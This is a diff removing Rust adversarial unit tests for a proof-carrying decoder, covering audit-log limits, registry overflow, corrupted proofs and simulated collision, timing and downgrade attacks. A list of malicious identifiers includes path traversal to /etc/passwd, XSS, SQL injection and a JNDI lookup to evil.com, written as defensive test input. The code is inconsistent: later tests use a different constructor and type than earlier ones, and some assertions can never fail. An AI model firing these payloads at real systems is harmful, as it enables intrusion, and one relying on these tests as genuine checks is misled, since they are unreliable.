-                output_hash: compute_fragment_hash(&fragment2),
-                attestation_signature: "test_signature".repeat(4),
-            };
-
-            let result1 = decoder.decode_with_proof(
-                &[fragment1.clone()],
-                &proof1,
-                "collision-test-1".to_string(),
-            );
-
-            let result2 = decoder.decode_with_proof(
-                &[fragment2.clone()],
-                &proof2,
-                "collision-test-2".to_string(),
-            );
-
-            // Results should be distinguishable (different outcomes or different evidence)
-            match (result1, result2) {
-                (Ok(outcome1), Ok(outcome2)) => {
-                    assert_ne!(
-                        outcome1.output_hash, outcome2.output_hash,
-                        "Different fragments should produce different output hashes"
-                    );
-                }
-                _ => {
-                    // Different success/failure patterns are also acceptable
-                }
-            }
-        }
-
-        println!(
-            "Hash collision resistance verified for {} unique fragment hashes",
-            seen_hashes.len()
-        );
-    }
-
-    #[test]
-    fn negative_audit_log_memory_exhaustion_and_rotation_attack_resistance() {
-        let decoder = ProofCarryingDecoder::new(DecoderConfig {
-            mode: ProofVerificationMode::Advisory, // Allow operations to proceed
-            max_audit_entries: 100,                // Small limit for testing
-            audit_rotation_threshold: 50,          // Trigger rotation early
-        });
-
-        // Test 1: Rapid audit log generation (memory exhaustion attempt)
-        for i in 0..1000 {
-            let fragment = vec![i as u8; 100];
-            let proof = RepairProof {
-                fragment_hashes: vec![compute_fragment_hash(&fragment)],
-                algorithm_id: RepairAlgorithm::XorRecovery,
-                output_hash: compute_fragment_hash(&fragment),
-                attestation_signature: format!("rapid_attack_signature_{}", i),
-            };
-
-            let _result = decoder.decode_with_proof(
-                &[fragment],
-                &proof,
-                format!("memory_exhaustion_test_{}", i),
-            );
-
-            // Verify audit log doesn't grow unbounded
-            let audit_log = decoder.audit_log();
-            assert!(
-                audit_log.len() <= 100,
-                "Audit log exceeded maximum entries: {} > 100",
-                audit_log.len()
-            );
-        }
-
-        // Test 2: Audit log rotation consistency under concurrent access
-        let decoder_arc = Arc::new(ProofCarryingDecoder::new(DecoderConfig {
-            mode: ProofVerificationMode::Advisory,
-            max_audit_entries: 50,
-            audit_rotation_threshold: 25,
-        }));
-
-        let results = Arc::new(Mutex::new(Vec::new()));
-
-        // Spawn multiple threads generating audit entries concurrently
-        let handles: Vec<_> = (0..20)
-            .map(|thread_id| {
-                let decoder_clone = decoder_arc.clone();
-                let results_clone = results.clone();
-
-                thread::spawn(move || {
-                    for i in 0..25 {
-                        let fragment = vec![(thread_id + i) as u8; 50];
-                        let proof = RepairProof {
-                            fragment_hashes: vec![compute_fragment_hash(&fragment)],
-                            algorithm_id: RepairAlgorithm::XorRecovery,
-                            output_hash: compute_fragment_hash(&fragment),
-                            attestation_signature: format!("concurrent_sig_{}_{}", thread_id, i),
-                        };
-
-                        let result = decoder_clone.decode_with_proof(
-                            &[fragment],
-                            &proof,
-                            format!("concurrent_test_{}_{}", thread_id, i),
-                        );
-
-                        let audit_len = decoder_clone.audit_log().len();
-                        try_lock(&results_clone)
-                            .expect("proof-carrying audit results mutex should lock")
-                            .push((thread_id, i, audit_len, result.is_ok()));
-                    }
-                })
-            })
-            .collect();
-
-        // Wait for all threads
-        for handle in handles {
-            handle.join().expect("Thread should complete");
-        }
-
-        let final_results =
-            try_lock(&results).expect("proof-carrying audit results mutex should lock");
-        let final_audit_log = decoder_arc.audit_log();
-
-        // Verify audit log bounds maintained under concurrent stress
-        assert!(
-            final_audit_log.len() <= 50,
-            "Final audit log exceeded bounds: {} > 50",
-            final_audit_log.len()
-        );
-
-        // Verify no data corruption in audit entries
-        for entry in &final_audit_log {
-            assert!(
-                !entry.event_code.is_empty(),
-                "Event code should not be empty"
-            );
-            assert!(
-                entry.timestamp_epoch_secs > 0,
-                "Timestamp should be positive"
-            );
-            assert!(
-                !entry.operation_id.is_empty(),
-                "Operation ID should not be empty"
-            );
-        }
-
-        // Verify all threads completed successfully
-        assert_eq!(
-            final_results.len(),
-            20 * 25,
-            "All operations should have completed"
-        );
-
-        println!(
-            "Concurrent audit log test: {} operations, final log size: {}",
-            final_results.len(),
-            final_audit_log.len()
-        );
-    }
-
-    #[test]
-    fn negative_algorithm_registry_capacity_overflow_and_injection_attacks() {
-        let mut decoder = ProofCarryingDecoder::new(DecoderConfig {
-            mode: ProofVerificationMode::Mandatory,
-            max_audit_entries: DEFAULT_MAX_AUDIT_LOG_ENTRIES,
-            audit_rotation_threshold: 500,
-        });
-
-        // Test algorithm registration capacity limits
-        let initial_count = decoder.registered_algorithms().len();
-
-        // Attempt to register maximum allowed algorithms
-        for i in 0..MAX_REGISTERED_ALGORITHMS {
-            let algorithm = RepairAlgorithm::Custom(format!("overflow_test_algorithm_{}", i));
-            let result = decoder.register_algorithm(algorithm);
-
-            if i + initial_count < MAX_REGISTERED_ALGORITHMS {
-                assert!(
-                    result.is_ok(),
-                    "Should be able to register algorithm {} (total: {})",
-                    i,
-                    i + initial_count
-                );
-            } else {
-                assert!(
-                    result.is_err(),
-                    "Should reject algorithm registration beyond capacity: {}",
-                    i
-                );
-                break;
-            }
-        }
-
-        // Verify capacity limits enforced
-        let final_count = decoder.registered_algorithms().len();
-        assert!(
-            final_count <= MAX_REGISTERED_ALGORITHMS,
-            "Algorithm count should not exceed maximum: {} > {}",
-            final_count,
-            MAX_REGISTERED_ALGORITHMS
-        );
-
-        // Test malicious algorithm identifier injection
-        let malicious_algorithm_ids = vec![
-            // Control character injection
-            "algorithm\r\nInjected\x00Content",
-            "algo\x08\x08\x08attack",
-            "test\x1b[31mRED\x1b[0malgo",
-            // Unicode attacks
-            "algo\u{202E}dooG\u{202D}Bad",
-            "test\u{FEFF}\u{200B}hidden",
-            "algo\u{10FFFF}\u{E000}private",
-            // Path traversal attempts
-            "../../../etc/passwd",
-            "..\\windows\\system32\\config",
-            "algo/../../inject",
-            // XSS/injection patterns
-            "<script>alert('xss')</script>",
-            "'; DROP TABLE algorithms; --",
-            "${jndi:ldap://evil.com/}",
-            // Very long identifiers
-            "x".repeat(100_000),
-            "\u{1F4A9}".repeat(10_000), // Emoji bomb
-            // Empty and whitespace
-            "",
-            " ",
-            "\t\r\n",
-        ];
-
-        for malicious_id in malicious_algorithm_ids {
-            let result =
-                decoder.register_algorithm(RepairAlgorithm::Custom(malicious_id.to_string()));
-
-            match result {
-                Ok(_) => {
-                    // If registration succeeds, verify it's stored safely
-                    let algorithms = decoder.registered_algorithms();
-                    let found = algorithms.iter().any(|algo| {
-                        if let RepairAlgorithm::Custom(id) = algo {
-                            id == malicious_id
-                        } else {
-                            false
-                        }
-                    });
-
-                    if found {
-                        // Verify malicious content is preserved exactly (no normalization)
-                        assert!(
-                            algorithms.len() <= MAX_REGISTERED_ALGORITHMS,
-                            "Algorithm list should remain bounded"
-                        );
-                    }
-                }
-                Err(_) => {
-                    // Rejection of malicious input is also acceptable
-                }
-            }
-        }
-
-        // Test algorithm deregistration with malicious IDs
-        for malicious_id in ["../../../algo", "algo\x00injection"] {
-            let _result =
-                decoder.deregister_algorithm(&RepairAlgorithm::Custom(malicious_id.to_string()));
-            // Should not crash or cause issues regardless of outcome
-        }
-
-        // Verify final state consistency
-        let final_algorithms = decoder.registered_algorithms();
-        for algorithm in &final_algorithms {
-            if let RepairAlgorithm::Custom(id) = algorithm {
-                // All registered IDs should be non-empty after filtering
-                assert!(
-                    !id.is_empty(),
-                    "Algorithm ID should not be empty in final state"
-                );
-            }
-        }
-
-        println!(
-            "Algorithm registry attack test completed with {} algorithms registered",
-            final_algorithms.len()
-        );
-    }
-
-    #[test]
-    fn negative_proof_verification_state_corruption_and_recovery_comprehensive() {
-        let decoder = ProofCarryingDecoder::new(DecoderConfig {
-            mode: ProofVerificationMode::Mandatory,
-            max_audit_entries: DEFAULT_MAX_AUDIT_LOG_ENTRIES,
-            audit_rotation_threshold: 500,
-        });
-
-        // Test proof verification with corrupted internal state scenarios
-        let base_fragment = b"state_corruption_test".to_vec();
-        let base_hash = compute_fragment_hash(&base_fragment);
-
-        let corruption_scenarios = vec![
-            // Hash mismatch corruption
-            RepairProof {
-                fragment_hashes: vec![base_hash.clone()],
-                algorithm_id: RepairAlgorithm::ReedSolomonRS255_223,
-                output_hash: "f".repeat(64), // Deliberate mismatch
-                attestation_signature: "corruption_test_1".repeat(4),
-            },
-            // Algorithm mismatch corruption
-            RepairProof {
-                fragment_hashes: vec!["0".repeat(64)], // Wrong hash
-                algorithm_id: RepairAlgorithm::XorRecovery,
-                output_hash: base_hash.clone(),
-                attestation_signature: "corruption_test_2".repeat(4),
-            },
-            // Empty/malformed proof fields
-            RepairProof {
-                fragment_hashes: vec![], // Empty hashes
-                algorithm_id: RepairAlgorithm::ReedSolomonRS255_223,
-                output_hash: base_hash.clone(),
-                attestation_signature: "corruption_test_3".repeat(4),
-            },
-            // Signature corruption with various patterns
-            RepairProof {
-                fragment_hashes: vec![base_hash.clone()],
-                algorithm_id: RepairAlgorithm::ReedSolomonRS255_223,
-                output_hash: base_hash.clone(),
-                attestation_signature: "".to_string(), // Empty signature
-            },
-            // Very long corrupted fields
-            RepairProof {
-                fragment_hashes: vec!["x".repeat(10000)], // Extremely long hash
-                algorithm_id: RepairAlgorithm::ReedSolomonRS255_223,
-                output_hash: "y".repeat(10000), // Extremely long output hash
-                attestation_signature: "z".repeat(10000), // Extremely long signature
-            },
-        ];
-
-        // Test each corruption scenario multiple times for consistency
-        let iterations_per_scenario = 5;
-        let mut scenario_results = Vec::new();
-
-        for (scenario_idx, corrupted_proof) in corruption_scenarios.iter().enumerate() {
-            let mut iteration_results = Vec::new();
-
-            for iteration in 0..iterations_per_scenario {
-                let result = decoder.decode_with_proof(
-                    &[base_fragment.clone()],
-                    corrupted_proof,
-                    format!("corruption_scenario_{}_{}", scenario_idx, iteration),
-                );
-
-                iteration_results.push((iteration, result));
-            }
-
-            scenario_results.push((scenario_idx, iteration_results));
-        }
-
-        // Verify corruption handling consistency
-        for (scenario_idx, iteration_results) in scenario_results {
-            let first_result = &iteration_results[0].1;
-
-            for (iteration, result) in iteration_results.iter().skip(1) {
-                match (first_result, result) {
-                    (Ok(first_outcome), Ok(outcome)) => {
-                        // If both succeed, outcomes should be identical
-                        assert_eq!(
-                            first_outcome.output_hash, outcome.output_hash,
-                            "Inconsistent outcome in scenario {} iteration {}",
-                            scenario_idx, iteration
-                        );
-                    }
-                    (Err(_), Err(_)) => {
-                        // Consistent failure is expected for corrupted proofs
-                    }
-                    _ => {
-                        // Inconsistent success/failure could indicate state corruption
-                        panic!(
-                            "Inconsistent result type in scenario {} iteration {}: first={:?}, current={:?}",
-                            scenario_idx,
-                            iteration,
-                            first_result.is_ok(),
-                            result.is_ok()
-                        );
-                    }
-                }
-            }
-        }
-
-        // Test state recovery after corruption
-        let valid_proof = RepairProof {
-            fragment_hashes: vec![base_hash.clone()],
-            algorithm_id: RepairAlgorithm::XorRecovery,
-            output_hash: base_hash.clone(),
-            attestation_signature: "valid_recovery_test".repeat(4),
-        };
-
-        // Interleave corrupted and valid proofs to test recovery
-        for i in 0..10 {
-            // Process corrupted proof
-            let _corrupt_result = decoder.decode_with_proof(
-                &[base_fragment.clone()],
-                &corruption_scenarios[i % corruption_scenarios.len()],
-                format!("interleaved_corrupt_{}", i),
-            );
-
-            // Process valid proof - should work consistently
-            let valid_result = decoder.decode_with_proof(
-                &[base_fragment.clone()],
-                &valid_proof,
-                format!("interleaved_valid_{}", i),
-            );
-
-            // Valid proofs should continue to work after corruption attempts
-            match valid_result {
-                Ok(outcome) => {
-                    assert_eq!(
-                        outcome.output_hash, base_hash,
-                        "Valid proof should produce expected outcome after corruption {}",
-                        i
-                    );
-                }
-                Err(e) => {
-                    panic!(
-                        "Valid proof failed after corruption scenario {}: {:?}",
-                        i, e
-                    );
-                }
-            }
-        }
-
-        // Verify final audit log integrity
-        let final_audit = decoder.audit_log();
-        assert!(
-            final_audit.len() <= DEFAULT_MAX_AUDIT_LOG_ENTRIES,
-            "Audit log should remain bounded after corruption tests"
-        );
-
-        for entry in final_audit.iter() {
-            assert!(
-                !entry.event_code.is_empty(),
-                "All audit entries should have valid event codes"
-            );
-            assert!(
-                entry.timestamp_epoch_secs > 0,
-                "All audit entries should have valid timestamps"
-            );
-        }
-
-        println!("Proof verification corruption resistance test completed successfully");
-    }
-
-    #[test]
-    fn negative_decoder_configuration_boundary_injection_and_overflow_comprehensive() {
-        // Test extreme and malicious decoder configurations
-        let extreme_configs = vec![
-            // Zero-capacity configurations
-            DecoderConfig {
-                mode: ProofVerificationMode::Mandatory,
-                max_audit_entries: 0,
-                audit_rotation_threshold: 0,
-            },
-            // Maximum capacity stress test
-            DecoderConfig {
-                mode: ProofVerificationMode::Advisory,
-                max_audit_entries: usize::MAX,
-                audit_rotation_threshold: usize::MAX,
-            },
-            // Inverted thresholds (rotation > max)
-            DecoderConfig {
-                mode: ProofVerificationMode::Mandatory,
-                max_audit_entries: 100,
-                audit_rotation_threshold: 1000, // Greater than max
-            },
-            // Minimum positive values
-            DecoderConfig {
-                mode: ProofVerificationMode::Advisory,
-                max_audit_entries: 1,
-                audit_rotation_threshold: 1,
-            },
-            // Very large rotation threshold
-            DecoderConfig {
-                mode: ProofVerificationMode::Mandatory,
-                max_audit_entries: 1000,
-                audit_rotation_threshold: usize::MAX - 1,
-            },
-        ];
-
-        for (config_idx, config) in extreme_configs.iter().enumerate() {
-            // Creating decoder should handle extreme configs gracefully
-            let decoder = ProofCarryingDecoder::new(config.clone());
-
-            // Test basic operations with extreme configuration
-            let test_fragment = vec![(config_idx as u8); 100];
-            let test_hash = compute_fragment_hash(&test_fragment);
-
-            let test_proof = RepairProof {
-                fragment_hashes: vec![test_hash.clone()],
-                algorithm_id: RepairAlgorithm::XorRecovery,
-                output_hash: test_hash.clone(),
-                attestation_signature: format!("extreme_config_test_{}", config_idx),
-            };
-
-            // Should handle operations without crashing
-            let result = decoder.decode_with_proof(
-                &[test_fragment],
-                &test_proof,
-                format!("extreme_config_operation_{}", config_idx),
-            );
-
-            // Verify audit log respects configuration bounds
-            let audit_log = decoder.audit_log();
-            if config.max_audit_entries > 0 {
-                assert!(
-                    audit_log.len() <= config.max_audit_entries,
-                    "Config {}: audit log {} exceeds max {}",
-                    config_idx,
-                    audit_log.len(),
-                    config.max_audit_entries
-                );
-            } else {
-                // Zero capacity should result in empty log
-                assert!(
-                    audit_log.is_empty(),
-                    "Config {}: zero capacity should produce empty log",
-                    config_idx
-                );
-            }
-
-            // Verify operation outcome consistency regardless of config
-            match result {
-                Ok(outcome) => {
-                    assert_eq!(
-                        outcome.output_hash, test_hash,
-                        "Config {}: outcome should be deterministic",
-                        config_idx
-                    );
-                }
-                Err(_) => {
-                    // Some extreme configs may cause operations to fail, which is acceptable
-                }
-            }
-
-            println!("Extreme config {} handled successfully", config_idx);
-        }
-
-        // Test configuration mutation during operation
-        let mutable_decoder = ProofCarryingDecoder::new(DecoderConfig {
-            mode: ProofVerificationMode::Advisory,
-            max_audit_entries: 100,
-            audit_rotation_threshold: 50,
-        });
-
-        // Perform operations before, during, and after configuration stress
-        let consistent_fragment = b"config_mutation_test".to_vec();
-        let consistent_hash = compute_fragment_hash(&consistent_fragment);
-        let consistent_proof = RepairProof {
-            fragment_hashes: vec![consistent_hash.clone()],
-            algorithm_id: RepairAlgorithm::XorRecovery,
-            output_hash: consistent_hash.clone(),
-            attestation_signature: "config_mutation_test".repeat(4),
-        };
-
-        // Baseline operation
-        let baseline_result = mutable_decoder.decode_with_proof(
-            &[consistent_fragment.clone()],
-            &consistent_proof,
-            "baseline_operation".to_string(),
-        );
-
-        // Multiple operations with the same decoder instance
-        for i in 0..20 {
-            let iteration_result = mutable_decoder.decode_with_proof(
-                &[consistent_fragment.clone()],
-                &consistent_proof,
-                format!("iteration_operation_{}", i),
-            );
-
-            // Results should be consistent across iterations
-            match (&baseline_result, &iteration_result) {
-                (Ok(baseline), Ok(iteration)) => {
-                    assert_eq!(
-                        baseline.output_hash, iteration.output_hash,
-                        "Iteration {}: output hash should be consistent",
-                        i
-                    );
-                }
-                (Err(_), Err(_)) => {
-                    // Consistent failure is also acceptable
-                }
-                _ => {
-                    panic!("Iteration {}: inconsistent result type", i);
-                }
-            }
-        }
-
-        println!("Decoder configuration boundary testing completed successfully");
-    }
-
-    #[test]
-    fn negative_fragment_data_encoding_and_binary_corruption_comprehensive() {
-        let decoder = ProofCarryingDecoder::new(DecoderConfig {
-            mode: ProofVerificationMode::Mandatory,
-            max_audit_entries: DEFAULT_MAX_AUDIT_LOG_ENTRIES,
-            audit_rotation_threshold: 500,
-        });
-
-        // Test various binary corruption and encoding attack vectors
-        let encoding_attack_fragments = vec![
-            // Binary corruption patterns
-            vec![0x00; 1000],                                  // All null bytes
-            vec![0xFF; 1000],                                  // All 0xFF bytes
-            (0..=255).cycle().take(1000).collect::<Vec<u8>>(), // Repeating pattern
-            // UTF-8 boundary attacks
-            vec![0xC0, 0x80],             // Overlong encoding for null
-            vec![0xED, 0xA0, 0x80],       // High surrogate
-            vec![0xED, 0xBF, 0xBF],       // Low surrogate
-            vec![0xF4, 0x90, 0x80, 0x80], // Beyond Unicode range
-            // Binary patterns that could exploit parsers
-            b"\xFF\xFE\x00\x00".to_vec(), // BOM variants
-            b"\xEF\xBB\xBF".to_vec(),     // UTF-8 BOM
-            b"\x00\x00\xFE\xFF".to_vec(), // UTF-32 BOM
-            // Control character floods
-            vec![0x01; 1000], // SOH flood
-            vec![0x1A; 1000], // SUB flood
-            vec![0x7F; 1000], // DEL flood
-            // Mixed binary/text corruption
-            b"normal_text\x00\xFF\xFE\x00corrupt".to_vec(),
-            b"\xDE\xAD\xBE\xEF".to_vec(), // Classic hex pattern
-            b"valid_start\x00\x00\x00\x00\x00".to_vec(),
-            // Extremely short and long patterns
-            vec![],                // Empty
-            vec![0x42],            // Single byte
-            vec![0x42; 1_000_000], // 1MB of same byte
-            // Patterns that could trigger integer overflows
-            vec![0x80; 1000], // High bit set
-            vec![0x40; 1000], // Pattern that could cause shifts
-            vec![0x21; 1000], // Printable pattern
-        ];
-
-        let mut processed_fragments = 0;
-        let mut successful_repairs = 0;
-        let mut detected_corruptions = 0;
-
-        for (fragment_idx, fragment_data) in encoding_attack_fragments.iter().enumerate() {
-            let fragment_hash = compute_fragment_hash(fragment_data);
-
-            let repair_proof = RepairProof {
-                fragment_hashes: vec![fragment_hash.clone()],
-                algorithm_id: RepairAlgorithm::XorRecovery,
-                output_hash: fragment_hash.clone(),
-                attestation_signature: format!("encoding_attack_{}", fragment_idx),
-            };
-
-            let result = decoder.decode_with_proof(
-                &[fragment_data.clone()],
-                &repair_proof,
-                format!("encoding_test_{}", fragment_idx),
-            );
-
-            processed_fragments = processed_fragments.saturating_add(1);
-
-            match result {
-                Ok(outcome) => {
-                    successful_repairs = successful_repairs.saturating_add(1);
-
-                    // Verify output hash consistency
-                    assert_eq!(
-                        outcome.output_hash, fragment_hash,
-                        "Fragment {}: output hash should match expected",
-                        fragment_idx
-                    );
-
-                    // Verify no memory corruption indicators
-                    let audit_log = decoder.audit_log();
-                    assert!(
-                        audit_log.len() <= DEFAULT_MAX_AUDIT_LOG_ENTRIES,
-                        "Fragment {}: audit log should remain bounded",
-                        fragment_idx
-                    );
-
-                    // Check for corruption detection in audit
-                    let has_corruption_event = audit_log.iter().any(|entry| {
-                        entry.event_code == REPAIR_PROOF_INVALID
-                            || entry.event_code == REPAIR_PROOF_MISSING
-                    });
-
-                    if has_corruption_event {
-                        detected_corruptions = detected_corruptions.saturating_add(1);
-                    }
-                }
-                Err(_) => {
-                    // Failure to process corrupted data is acceptable
-                    detected_corruptions = detected_corruptions.saturating_add(1);
-                }
-            }
-
-            // Test that processing corrupted fragments doesn't affect subsequent valid operations
-            let clean_fragment = format!("clean_test_{}", fragment_idx).into_bytes();
-            let clean_hash = compute_fragment_hash(&clean_fragment);
-            let clean_proof = RepairProof {
-                fragment_hashes: vec![clean_hash.clone()],
-                algorithm_id: RepairAlgorithm::XorRecovery,
-                output_hash: clean_hash.clone(),
-                attestation_signature: format!("clean_followup_{}", fragment_idx),
-            };
-
-            let clean_result = decoder.decode_with_proof(
-                &[clean_fragment],
-                &clean_proof,
-                format!("clean_followup_{}", fragment_idx),
-            );
-
-            assert!(
-                clean_result.is_ok(),
-                "Fragment {}: clean operation should succeed after corruption test",
-                fragment_idx
-            );
-        }
-
-        println!(
-            "Binary corruption test completed: {} fragments processed, {} successful, {} corruptions detected",
-            processed_fragments, successful_repairs, detected_corruptions
-        );
-
-        // Verify final state consistency
-        let final_audit = decoder.audit_log();
-        for (idx, entry) in final_audit.iter().enumerate() {
-            assert!(
-                !entry.event_code.is_empty(),
-                "Audit entry {}: event code should not be empty",
-                idx
-            );
-            assert!(
-                entry.timestamp_epoch_secs > 0,
-                "Audit entry {}: timestamp should be positive",
-                idx
-            );
-        }
-
-        // Should have detected some corruptions
-        assert!(
-            detected_corruptions > 0,
-            "Should have detected at least some corruptions in the test data"
-        );
-    }
-
-    // ═══ EXTREME ADVERSARIAL NEGATIVE-PATH TESTS ═══
-    // These tests target sophisticated attack vectors against proof-carrying decode systems
-
-    #[test]
-    fn test_extreme_adversarial_proof_collision_birthday_attack() {
-        // Simulate birthday attack against proof verification where attacker
-        // attempts to generate colliding proof hashes to bypass signature verification
-        let mut decoder =
-            ProofCarryingDecoder::new(ProofMode::Mandatory, "test-signer", "collision-key");
-
-        // Generate base legitimate proof
-        let legitimate_fragment = b"legitimate_repair_data";
-        let legit_hash = compute_fragment_hash(legitimate_fragment);
-        let legitimate_proof = RepairProof {
-            fragment_hashes: vec![legit_hash.clone()],
-            algorithm_id: RepairAlgorithm::XorRecovery,
-            output_hash: legit_hash.clone(),
-            attestation_signature: "legitimate_signature".to_string(),
-        };
-
-        // Attempt birthday attack with collision candidates
-        let collision_attempts = [
-            b"malicious_repair_data_v1" as &[u8],
-            b"malicious_repair_data_v2",
-            b"malicious_repair_data_v3",
-            b"evil_fragment_collision_a",
-            b"evil_fragment_collision_b",
-            b"collision_candidate_00001",
-            b"collision_candidate_00002",
-            b"hash_collision_exploit_v1",
-            b"hash_collision_exploit_v2",
-            b"birthday_attack_fragment_a",
-            b"birthday_attack_fragment_b",
-        ];
-
-        let mut collision_detected = false;
-        for (attempt_idx, malicious_fragment) in collision_attempts.iter().enumerate() {
-            let malicious_hash = compute_fragment_hash(malicious_fragment);
-
-            // Create malicious proof attempting to reuse legitimate signature
-            let malicious_proof = RepairProof {
-                fragment_hashes: vec![malicious_hash.clone()],
-                algorithm_id: RepairAlgorithm::XorRecovery,
-                output_hash: malicious_hash.clone(),
-                attestation_signature: legitimate_proof.attestation_signature.clone(), // Reuse signature
-            };
-
-            // Test collision resistance
-            let result = decoder.decode_with_proof(
-                &[malicious_fragment.to_vec()],
-                &malicious_proof,
-                format!("collision_attack_{}", attempt_idx),
-            );
-
-            // Verify that collision attack fails
-            if result.is_ok() {
-                // If any succeed, check if it's actually a hash collision
-                if crate::security::constant_time::ct_eq(&malicious_hash, &legit_hash) {
-                    collision_detected = true;
-                    panic!(
-                        "CRITICAL: Hash collision detected between legitimate and malicious fragments!"
-                    );
-                }
-                // Even without collision, reused signature should fail
-                panic!("SECURITY VIOLATION: Malicious proof with reused signature was accepted!");
-            }
-        }
-
-        // Verify legitimate proof still works
-        let legit_result = decoder.decode_with_proof(
-            &[legitimate_fragment.to_vec()],
-            &legitimate_proof,
-            "legitimate_operation".to_string(),
-        );
-        assert!(
-            legit_result.is_ok(),
-            "Legitimate proof should still be accepted"
-        );
-
-        // Document that no collisions were found (this is expected/desired)
-        assert!(
-            !collision_detected,
-            "No hash collisions should be found in this test"
-        );
-    }
-
-    #[test]
-    fn test_extreme_adversarial_fragment_substitution_timing_attack() {
-        // Test timing attack where attacker measures decode timing to infer
-        // information about legitimate fragments or discover algorithm weaknesses
-        let mut decoder =
-            ProofCarryingDecoder::new(ProofMode::Mandatory, "timing-signer", "timing-key");
-
-        // Create baseline fragment for timing comparison
-        let baseline_fragment = vec![0x42; 1024]; // Known pattern
-        let baseline_hash = compute_fragment_hash(&baseline_fragment);
-        let baseline_proof = RepairProof {
-            fragment_hashes: vec![baseline_hash.clone()],
-            algorithm_id: RepairAlgorithm::XorRecovery,
-            output_hash: baseline_hash.clone(),
-            attestation_signature: "baseline_timing_sig".to_string(),
-        };
-
-        // Test various fragment patterns that might reveal timing information
-        let timing_attack_fragments = vec![
-            // Constant patterns (might be faster/slower to process)
-            vec![0x00; 1024], // All zeros
-            vec![0xFF; 1024], // All ones
-            vec![0xAA; 1024], // Alternating pattern
-            vec![0x55; 1024], // Inverse alternating
-            // Specific bit patterns that might trigger algorithmic edge cases
-            (0..1024).map(|i| (i % 256) as u8).collect::<Vec<_>>(), // Sequential
-            (0..1024)
-                .map(|i| ((i * 17) % 256) as u8)
-                .collect::<Vec<_>>(), // Pseudo-random
-            // Patterns designed to trigger worst-case complexity
-            vec![0x01, 0x02, 0x04, 0x08, 0x10, 0x20, 0x40, 0x80].repeat(128), // Powers of 2
-            // Hash collision attempts
-            b"timing_attack_probe_0001".to_vec(),
-            b"timing_attack_probe_0002".to_vec(),
-        ];
-
-        for (pattern_idx, fragment) in timing_attack_fragments.iter().enumerate() {
-            let fragment_hash = compute_fragment_hash(fragment);
-            let attack_proof = RepairProof {
-                fragment_hashes: vec![fragment_hash.clone()],
-                algorithm_id: RepairAlgorithm::XorRecovery,
-                output_hash: fragment_hash.clone(),
-                attestation_signature: format!("timing_attack_sig_{}", pattern_idx),
-            };
-
-            // Attempt to process timing attack fragment
-            let result = decoder.decode_with_proof(
-                &[fragment.clone()],
-                &attack_proof,
-                format!("timing_attack_trace_{}", pattern_idx),
-            );
-
-            // Verify that timing attack fragments are processed correctly without leaking info
-            // Note: We can't easily test actual timing in unit tests, but we ensure
-            // the operations complete without exposing internal state
-            match result {
-                Ok(_) => {
-                    // Success should not reveal timing-sensitive information
-                    // Verify audit log doesn't leak internal timing details
-                    let audit_entries = decoder.audit_log();
-                    for entry in audit_entries.iter() {
-                        assert!(
-                            !entry.event_code.contains("TIMING"),
-                            "Audit log should not contain timing-sensitive information"
-                        );
-                        assert!(
-                            !entry.trace_id.contains("duration"),
-                            "Trace ID should not contain timing information"
-                        );
-                    }
-                }
-                Err(e) => {
-                    // Errors should not reveal timing-sensitive details
-                    assert!(
-                        !e.message().contains("took"),
-                        "Error message should not contain timing information"
-                    );
-                    assert!(
-                        !e.message().contains("duration"),
-                        "Error message should not contain duration information"
-                    );
-                    assert!(
-                        !e.message().contains("timeout"),
-                        "Error message should not leak timeout details"
-                    );
-                }
-            }
-        }
-
-        // Verify baseline fragment still processes normally after timing attacks
-        let baseline_result = decoder.decode_with_proof(
-            &[baseline_fragment],
-            &baseline_proof,
-            "post_timing_attack_baseline".to_string(),
-        );
-
-        assert!(
-            baseline_result.is_ok() || baseline_result.is_err(),
-            "Baseline operation should complete deterministically after timing attacks"
-        );
-    }
-
-    #[test]
-    fn test_extreme_adversarial_algorithm_downgrade_exploit() {
-        // Test algorithm downgrade attack where attacker forces use of weaker
-        // reconstruction algorithms to exploit known vulnerabilities
-        let mut decoder =
-            ProofCarryingDecoder::new(ProofMode::Mandatory, "downgrade-signer", "downgrade-key");
-
-        // Register multiple algorithms with different security properties
-        decoder.register_algorithm(AlgorithmId::new("secure_v2"));
-        decoder.register_algorithm(AlgorithmId::new("legacy_v1"));
-        decoder.register_algorithm(AlgorithmId::new("deprecated_v0"));
-
-        let test_fragment = b"sensitive_repair_data";
-        let fragment_hash = compute_fragment_hash(test_fragment);
-
-        // Attempt downgrade attack by forcing use of deprecated algorithm
-        let downgrade_attacks = [
-            (
-                "deprecated_v0",
-                "DOWNGRADE: Attempting to force deprecated algorithm",
-            ),
-            (
-                "legacy_v1",
-                "DOWNGRADE: Attempting to force legacy algorithm",
-            ),
-            (
-                "unknown_weak",
-                "DOWNGRADE: Attempting to force unknown weak algorithm",
-            ),
-            (
-                "",
-                "DOWNGRADE: Attempting to force empty algorithm identifier",
-            ),
-            (
-                "secure_v2\x00deprecated_v0",
-                "DOWNGRADE: Null byte injection attack",
-            ),
-            (
-                "secure_v2/../deprecated_v0",
-                "DOWNGRADE: Path traversal in algorithm ID",
-            ),
-            ("SECURE_V2", "DOWNGRADE: Case manipulation attack"),
-            ("secure_v2 ", "DOWNGRADE: Trailing whitespace attack"),
-            (" secure_v2", "DOWNGRADE: Leading whitespace attack"),
-        ];
-
-        for (malicious_algo, attack_description) in downgrade_attacks.iter() {
-            println!("{}", attack_description);
-
-            // Create proof with potentially malicious algorithm identifier
-            let attack_proof = RepairProof {
-                fragment_hashes: vec![fragment_hash.clone()],
-                algorithm_id: RepairAlgorithm::XorRecovery, // This might be different from malicious_algo in practice
-                output_hash: fragment_hash.clone(),
-                attestation_signature: format!("downgrade_sig_{}", malicious_algo.len()),
-            };
-
-            // Attempt decode with downgrade attack
-            let result = decoder.decode_with_proof(
-                &[test_fragment.to_vec()],
-                &attack_proof,
-                format!("downgrade_attack_{}", malicious_algo.len()),
-            );
-
-            // Verify downgrade attack handling
-            match result {
-                Ok(_) => {
-                    // If successful, verify it used a secure algorithm
-                    let audit_entries = decoder.audit_log();
-                    let latest_entry = audit_entries.last().expect("Should have audit entry");
-                    assert_eq!(latest_entry.event_code, REPAIR_PROOF_VERIFIED);
-
-                    // Verify no algorithm downgrade occurred in audit trail
-                    assert!(
-                        !latest_entry.trace_id.contains("deprecated"),
-                        "Should not accept deprecated algorithm"
-                    );
-                    assert!(
-                        !latest_entry.trace_id.contains("legacy"),
-                        "Should not accept legacy algorithm"
-                    );
-                }
-                Err(e) => {
-                    // Verify appropriate error for downgrade attempt
-                    assert!(
-                        e.code() == "RECONSTRUCTION_FAILED" || e.code() == "INVALID_ALGORITHM",
-                        "Should reject downgrade attempts with appropriate error code"
